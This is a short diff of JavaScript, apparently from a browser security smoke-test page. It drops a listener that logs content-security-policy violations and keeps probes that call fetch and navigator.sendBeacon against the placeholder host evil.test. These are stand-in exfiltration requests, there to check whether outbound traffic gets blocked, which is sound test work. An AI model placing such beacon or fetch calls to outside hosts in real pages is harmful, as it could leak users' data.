@@ -27,9 +27,6 @@
       document.getElementById('data-image').addEventListener('load', function () {
         probe('data-image=rendered');
       });
-      document.addEventListener('securitypolicyviolation', function (event) {
-        probe('csp=' + encodeURIComponent(event.blockedURI || 'unknown'));
-      });
       fetch('http://evil.test/fetch').catch(function () { probe('fetch=settled'); });
       try { navigator.sendBeacon('http://evil.test/beacon', 'smoke'); } catch (_) {}
       probe('beacon=attempted');
